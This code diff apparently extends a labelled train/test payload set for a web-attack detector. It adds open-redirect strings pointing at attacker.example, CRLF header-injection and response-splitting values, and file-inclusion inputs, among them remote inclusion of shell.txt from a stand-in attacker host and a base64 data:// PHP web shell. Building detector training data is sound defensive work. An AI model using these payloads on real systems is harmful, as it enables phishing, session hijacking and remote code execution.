@@ -112,6 +112,48 @@ PAYLOADS: dict[str, dict[str, tuple[str, ...]]] = {
         ),
     },
     # Paths that scanners probe for: secrets, backups, admin panels.
+    # Sends a user from our login page to an attacker's look-alike site.
+    "open_redirect": {
+        "train": (
+            "https://attacker.example/login",
+            "//attacker.example/",
+            "http://shop.example.com.attacker.example/",
+        ),
+        "test": (
+            "https:attacker.example/login",                # no slashes: browsers still go
+            "https:/attacker.example/",
+            "\\/attacker.example/",                       # \/ is read as //
+            "\\\\attacker.example\\login",                 # \\host works like //host
+        ),
+    },
+    # Raw CR/LF in a value that ends up in a response header: forged headers.
+    "crlf": {
+        "train": (
+            "/home\r\nSet-Cookie: session=attacker",
+            "en\r\nLocation: https://attacker.example/",
+            "x\r\nX-Injected: 1",
+        ),
+        "test": (
+            "/\nSet-Cookie: admin=1",                     # LF alone
+            "fr\r\n\r\nHTTP/1.1 200 OK\r\nContent-Length: 0",  # response splitting
+            "/\u560a\u560dSet-Cookie: x=1",               # U+560A/U+560D: some servers keep
+                                                         # only the low byte, 0x0A 0x0D
+        ),
+    },
+    # Make the app include a file or stream of the attacker's choosing.
+    "file_inclusion": {
+        "train": (
+            "php://filter/convert.base64-encode/resource=index.php",
+            "data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOyA/Pg==",
+            "expect://id",
+        ),
+        "test": (
+            "PHP://filter/read=string.rot13/resource=config.php",
+            "zip://uploads/avatar.jpg#shell.php",
+            "http://files.attacker.example/shell.txt",     # remote inclusion
+            "\\\\attacker.example\\share\\shell.php",   # Windows UNC path
+        ),
+    },
     "scanner_paths": {
         "train": (
             "/.env", "/.git/config", "/wp-admin/", "/phpmyadmin/", "/admin.php",
@@ -149,7 +191,8 @@ PAYLOADS: dict[str, dict[str, tuple[str, ...]]] = {
 }
 
 # Families whose payloads are inserted into request fields as strings.
-INJECTION_FAMILIES: tuple[str, ...] = ("sqli", "xss", "traversal", "cmdi", "ssrf", "log4shell")
+INJECTION_FAMILIES: tuple[str, ...] = ("sqli", "xss", "traversal", "cmdi", "ssrf", "log4shell",
+                                       "open_redirect", "crlf", "file_inclusion")
 
 
 def pool(family: str, split: str) -> tuple[str, ...]:
